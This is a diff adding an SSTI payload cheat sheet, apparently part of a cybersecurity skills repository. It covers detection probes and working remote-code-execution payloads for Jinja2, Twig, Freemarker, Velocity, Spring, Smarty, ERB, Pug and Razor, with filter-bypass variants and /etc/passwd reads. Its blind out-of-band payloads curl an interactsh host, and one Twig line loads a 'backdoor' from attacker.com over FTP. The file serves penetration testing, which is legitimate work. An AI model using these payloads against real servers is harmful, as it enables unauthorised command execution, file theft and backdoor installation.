@@ -1,0 +1,265 @@
+# SSTI Multi-Engine Payload Reference — claude-cybersecurity-skills
+# Throw the detection probe → identify engine → use engine-specific RCE
+
+# =============================================================================
+# DETECTION (try each, look for math eval = 49)
+# =============================================================================
+
+# Jinja2 / Twig / Liquid (Python/PHP/Ruby)
+{{7*7}}
+{{ 7*'7' }}              # Jinja2: '7777777' / Twig: 49
+
+# Mako / Freemarker / Velocity / Spring (${...})
+${7*7}
+${T(java.lang.Math).pow(7,7)}    # Spring SpEL specific
+
+# Smarty
+{7*7}
+
+# Velocity (Java)
+#set($x=7*7)$x
+
+# Razor (.NET)
+@(7*7)
+
+# Pug (JS templates)
+#{7*7}
+
+# Handlebars (mostly client-side; rarely RCE)
+{{7*7}}                  # usually not evaluated
+
+# ERB (Ruby)
+<%= 7*7 %>
+
+# Liquid (Shopify / Jekyll)
+{{ 'a' | times:7 }}      # 'aaaaaaa'
+
+# Universal polyglot probe (look for any error or partial render)
+${{<%[%'"}}%\
+
+# =============================================================================
+# JINJA2 (Python / Flask / Django) — EXPLOITATION
+# =============================================================================
+
+# Basic info disclosure
+{{config}}                    # Flask config
+{{config.items()}}
+{{request}}
+{{self.__class__}}
+{{self.__class__.__mro__}}
+{{self.__class__.__mro__[1].__subclasses__()}}
+
+# Classic RCE via subprocess.Popen
+{{ ''.__class__.__mro__[2].__subclasses__()[408]('id',shell=True,stdout=-1).communicate()[0] }}
+
+# Universal Flask RCE
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+
+# Via cycler (Jinja2 internal)
+{{ cycler.__init__.__globals__.os.popen('id').read() }}
+
+# Via joiner
+{{ joiner.__init__.__globals__.os.popen('id').read() }}
+
+# Via namespace
+{{ namespace.__init__.__globals__.os.popen('id').read() }}
+
+# Via lipsum (jinja2 only)
+{{ lipsum.__globals__['os'].popen('id').read() }}
+{{ lipsum.__globals__['os'].listdir('/') }}
+
+# When {} blocked, use {% %}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "warning" in x.__name__ %}{{x()._module.__builtins__['__import__']('os').popen("id").read()}}{% endif %}{% endfor %}
+
+# Filter chain bypass
+{{ request|attr('application')|attr('__globals__')|attr('__getitem__')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')() }}
+
+# Bypass dot blocked
+{{ ''['__class__'] }}
+{{ request['application'] }}
+
+# Bypass __ blocked (Unicode/hex)
+{{ ''['\x5f\x5fclass\x5f\x5f'] }}
+{{ ''|attr('\x5f\x5fclass\x5f\x5f') }}
+
+# =============================================================================
+# TWIG (PHP / Symfony / Drupal 8+) — EXPLOITATION
+# =============================================================================
+
+# Probe self
+{{_self}}
+{{_self.env}}
+
+# Twig 1.x
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+
+# Twig via filter
+{{["id"]|filter("system")}}
+{{["id"]|map("system")|join}}
+
+# Twig + Drupal RCE
+{{ _self.env.setCache("ftp://attacker.com:2121") }}{{ _self.env.loadTemplate("backdoor") }}
+
+# Twig 2/3 sandboxed
+{{ ['id', 0] | sort('system') | join(',') }}
+
+# =============================================================================
+# FREEMARKER (Java) — EXPLOITATION
+# =============================================================================
+
+# Classic RCE
+${"freemarker.template.utility.Execute"?new()("id")}
+
+# New syntax (Freemarker 2.3.30+)
+<#assign value="freemarker.template.utility.Execute"?new()>${value("id")}
+
+# Via ObjectConstructor (older Freemarker)
+<#assign classloader=newClassLoader>${classloader.loadClass("java.lang.Runtime").getRuntime().exec("id")}
+
+# Via ServletContextResource
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+
+# =============================================================================
+# VELOCITY (Java) — EXPLOITATION
+# =============================================================================
+
+#set($x="")
+#set($rt=$x.class.forName("java.lang.Runtime"))
+#set($chr=$x.class.forName("java.lang.Character"))
+#set($str=$x.class.forName("java.lang.String"))
+#set($ex=$rt.getRuntime().exec("id"))
+$ex.waitFor()
+#set($out=$ex.getInputStream())
+#foreach($i in [1..$out.available()])$str.valueOf($chr.toChars($out.read()))#end
+
+# Shorter (newer Velocity)
+#set($e="exp")
+#set($a=$e.getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("id"))
+
+# =============================================================================
+# SPRING SPEL (Java) — EXPLOITATION
+# =============================================================================
+
+# Direct
+${T(java.lang.Runtime).getRuntime().exec("id")}
+${T(java.lang.Runtime).getRuntime().exec(new String[]{"sh","-c","id"})}
+
+# Via expression parser
+${new org.springframework.expression.spel.standard.SpelExpressionParser().parseExpression("T(java.lang.Runtime).getRuntime().exec('id')").getValue()}
+
+# When parens blocked
+T(java.lang.Runtime).getRuntime().exec({"id"})
+
+# Read files
+T(java.io.FileSystem).getFileSystem().getBooleanAttributes(new java.io.File("/etc/passwd"))
+
+# =============================================================================
+# SMARTY (PHP) — EXPLOITATION
+# =============================================================================
+
+# Smarty 2.x
+{php}echo `id`;{/php}
+
+# Smarty 3.x (sandboxed by default, but bypass)
+{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php system('id');?>",self::clearConfig())}
+
+# Via {literal} variant
+{literal}{php}system('id');{/php}{/literal}
+
+# =============================================================================
+# ERB (Ruby / Rails) — EXPLOITATION
+# =============================================================================
+
+<%= `id` %>
+<%= system("id") %>
+<%= Kernel.exec("id") %>
+<%= IO.popen("id").read %>
+<% require "open3"; o,_=Open3.capture2("id"); %><%= o %>
+
+# Via File
+<%= File.read("/etc/passwd") %>
+<%= File.open("/etc/passwd").read %>
+
+# =============================================================================
+# PUG (JavaScript) — EXPLOITATION
+# =============================================================================
+
+#{root.process.mainModule.require('child_process').spawnSync('id').stdout}
+- var x = global.process.mainModule.require('child_process').execSync('id').toString()
+= x
+
+# =============================================================================
+# RAZOR (.NET) — EXPLOITATION
+# =============================================================================
+
+@{
+  string cmd = "id";
+  System.Diagnostics.Process p = new System.Diagnostics.Process();
+  p.StartInfo.FileName = "cmd.exe";
+  p.StartInfo.Arguments = "/c " + cmd;
+  p.StartInfo.RedirectStandardOutput = true;
+  p.StartInfo.UseShellExecute = false;
+  p.Start();
+  string output = p.StandardOutput.ReadToEnd();
+}
+@output
+
+# =============================================================================
+# HANDLEBARS (rare RCE — only with helpers)
+# =============================================================================
+
+# Generally Handlebars is sandboxed. RCE requires:
+# - Custom helper that allows expression evaluation
+# - Or vulnerable Handlebars version with prototype pollution
+
+# Prototype pollution variant (if Handlebars is on the server with Node.js)
+{{#with "constructor"}}{{#with "constructor"}}{{#with split as |a|}}{{this.pop}}{{this.push "alert(1)"}}{{this.pop}}{{#with this.constructor}}{{#with constructor}}{{this "alert(1)"}}{{/with}}{{/with}}{{/with}}{{/with}}{{/with}}
+
+# =============================================================================
+# LIQUID (Shopify / Jekyll) — EXPLOITATION
+# =============================================================================
+
+# Liquid is mostly sandboxed; bugs are usually info disclosure
+{{ shop.metafields["custom"]["key"] }}        # Shopify
+{% for tag in site.tags %}{{ tag }}{% endfor %}   # Jekyll info disclosure
+
+# =============================================================================
+# BLIND SSTI (no reflection — use OOB / time)
+# =============================================================================
+
+# Jinja2 OOB via DNS
+{{''.__class__.__base__.__subclasses__()[X].__init__.__globals__['os'].popen('curl http://YOUR_INTERACTSH.oast.fun/').read()}}
+
+# Jinja2 time-based
+{{''.__class__.__base__.__subclasses__()[X].__init__.__globals__['os'].popen('sleep 5').read()}}
+
+# Freemarker OOB
+${"freemarker.template.utility.Execute"?new()("curl http://YOUR_INTERACTSH.oast.fun/")}
+
+# Twig OOB
+{{["nslookup YOUR_INTERACTSH.oast.fun"]|filter("system")}}
+
+# =============================================================================
+# ENGINE FINGERPRINTING (when introspection fails)
+# =============================================================================
+
+# Try each and observe error message
+{{7*7}}      → if "49": Jinja2 / Twig
+${7*7}       → if "49": Mako / Velocity / Freemarker / Spring
+{7*7}        → if "49": Smarty
+<%= 7*7 %>   → if "49": ERB
+
+# Then probe further:
+{{7*'7'}}    → '7777777' = Jinja2 / 49 = Twig
+{{config}}   → {Config {...}} = Jinja2
+
+${"a"?upper_case}  → "A" = Freemarker
+#set($x="a") $x.toUpperCase()  → "A" = Velocity
+
+# =============================================================================
+# Tools
+# =============================================================================
+# tplmap (epinna/tplmap) — auto-detect + exploit
+# python3 tplmap.py -u URL -d "param=value"
+#
+# Burp extension: TInjA (template injection analysis)
